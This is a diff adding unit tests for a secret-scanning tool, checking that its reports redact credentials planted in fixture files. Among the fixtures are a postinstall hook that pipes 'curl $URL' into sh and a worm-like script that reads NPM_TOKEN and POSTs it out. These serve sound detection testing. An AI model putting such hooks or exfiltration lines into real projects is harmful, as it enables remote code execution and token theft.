@@ -1,0 +1,119 @@
+"""No report format may contain a credential from the scanned files, whether or not a detector knows it."""
+
+import contextlib
+import io
+import json
+import os
+import tempfile
+import unittest
+from pathlib import Path
+
+from keyleak.audit import AuditOptions, run_audit
+from keyleak.cli import main
+from keyleak.models import finding_from_legacy
+from tests.test_detection_accuracy import KEYS, _chars
+
+UNKNOWN = {name: _chars(24) for name in ("next_line", "same_line", "worm")}
+FRAGMENT = 12
+
+
+def _cli(*args):
+    output = io.StringIO()
+    with contextlib.redirect_stdout(output), contextlib.redirect_stderr(io.StringIO()):
+        main(list(args))
+    return output.getvalue()
+
+
+def _project(root):
+    files = {
+        # Neighbours on the next line, on the same line, and cut by any fixed-width window.
+        "a.py": f'FIRST = "{KEYS["aws_access_key"]}"\nSECOND = "{KEYS["slack_token"]}"\n'
+                f'THIRD = "{KEYS["github_pat"]}"; FOURTH = "{KEYS["npm_token"]}"\n',
+        ".env": f'DB_LOGIN={UNKNOWN["next_line"]}\nSTRIPE={KEYS["stripe_secret_key"]}\n'
+                f'PADDING={"x" * 40}\nANTHROPIC={KEYS["anthropic_api_key"]}\n',
+        "b.js": f'login({{pin:"{UNKNOWN["same_line"]}",key:"{KEYS["slack_token"]}"}});\n',
+        # The credential is the name here, once longer than any name the report shows.
+        "c.json": f'{{"{KEYS["aws_access_key"]}": "{KEYS["github_pat"]}",\n'
+                  f'"{KEYS["anthropic_api_key"]}": "{KEYS["npm_token"]}"}}\n',
+        "package.json": json.dumps({"name": "x", "scripts": {
+            "postinstall": f'curl $URL | sh # {KEYS["github_pat"]}'}}),
+        "node_modules/w/index.js": f'const t = process.env.NPM_TOKEN; const p = "{UNKNOWN["worm"]}";\n'
+                                   'fetch(u, {method: "POST", body: t});\n'
+                                   'fs.writeFileSync("~/.config/x.js", t);\n',
+    }
+    for name, text in files.items():
+        path = Path(root, name)
+        path.parent.mkdir(parents=True, exist_ok=True)
+        path.write_text(text)
+    return set(UNKNOWN.values()) | {key for key in KEYS.values() if any(key in text for text in files.values())}
+
+
+class ReportRedactionTests(unittest.TestCase):
+    def assertNoFragment(self, secrets, output):
+        for secret in secrets:
+            leaked = [i for i in range(len(secret) - FRAGMENT + 1) if secret[i:i + FRAGMENT] in output]
+            self.assertFalse(leaked, f"{len(leaked)} fragments of a {len(secret)}-character secret in the report")
+
+    def test_local_report_formats(self):
+        with tempfile.TemporaryDirectory() as root:
+            secrets = _project(root)
+            for output_format in ("--json", "--sarif", "--markdown", "--html", None):
+                with self.subTest(output_format=output_format):
+                    output = _cli("local", root, "--launch-profile", "full", "--scan-node-modules",
+                                  *([output_format] if output_format else []))
+                    self.assertIn("github_pat", output)
+                    self.assertNoFragment(secrets, output)
+
+    def test_the_fixture_reaches_every_finding_that_quotes_source(self):
+        with tempfile.TemporaryDirectory() as root:
+            _project(root)
+            report = json.loads(_cli("local", root, "--scan-node-modules", "--json"))
+        types = {finding["type"] for finding in report["findings"]}
+        self.assertLessEqual({"npm_lifecycle_hook", "worm_shape_capability_triad", "github_pat"}, types)
+
+    def test_evidence_keeps_the_variable_name(self):
+        with tempfile.TemporaryDirectory() as root:
+            _project(root)
+            report = json.loads(_cli("local", root, "--json"))
+        snippets = {f["type"]: f["evidence"]["snippet"] for f in report["findings"] if f["source"].endswith(".env")}
+        self.assertRegex(snippets["stripe_secret_key"], r"^STRIPE = \[redacted:\w+\]$")
+
+    def test_archive_and_audit_artifacts(self):
+        with tempfile.TemporaryDirectory() as root, tempfile.TemporaryDirectory() as out:
+            secrets = _project(root)
+            self.assertNoFragment(secrets, _cli("archive", root))
+            run_audit(AuditOptions(target=root, intent="ship", out_dir=out))
+            artifacts = [path for path in Path(out).rglob("*") if path.is_file()]
+            self.assertTrue(artifacts)
+            for path in artifacts:
+                with self.subTest(artifact=path.name):
+                    self.assertNoFragment(secrets, path.read_text())
+
+    def test_page_lines_stay_out_of_web_scan_reports(self):
+        key = KEYS["anthropic_api_key"]
+        finding = finding_from_legacy({
+            "type": "anthropic_api_key", "value": key, "context": "Potential key found in app.js",
+            "context_lines": f"1: pin = {UNKNOWN['next_line']}\n2: {key[:90]}...",
+        })
+        self.assertNoFragment([key, UNKNOWN["next_line"]], json.dumps(finding.to_dict()))
+
+
+class AuditOutputTests(unittest.TestCase):
+    def test_a_later_scan_and_git_both_ignore_audit_output(self):
+        with tempfile.TemporaryDirectory() as root:
+            previous = os.getcwd()
+            os.chdir(root)
+            try:
+                Path("a.py").write_text("print(1)\n")
+                run_audit(AuditOptions(target=".", intent="ship"))
+                audits = Path(".keyleak/audits")
+                self.assertEqual((audits / ".gitignore").read_text(), "*\n")
+                (audits / "old.json").write_text(json.dumps({"key": KEYS["github_pat"]}))
+                report = json.loads(_cli("local", ".", "--json"))
+            finally:
+                os.chdir(previous)
+        self.assertEqual(report["findings"], [])
+
+
+if __name__ == "__main__":
+    unittest.main()
